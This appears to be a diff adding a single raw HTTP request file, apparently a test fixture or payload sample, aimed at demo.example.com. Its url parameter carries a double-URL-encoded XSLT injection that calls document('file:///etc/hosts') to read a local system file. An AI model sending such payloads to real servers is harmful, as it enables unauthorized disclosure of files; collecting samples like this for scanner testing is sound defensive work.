@@ -1,0 +1,4 @@
+GET /a?url=%253Cxsl%253Afor-each%2Bselect%253D%2522document%2528%2527file%253A%252F%252F%252Fetc%252Fhosts%2527%2529%2522%253E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
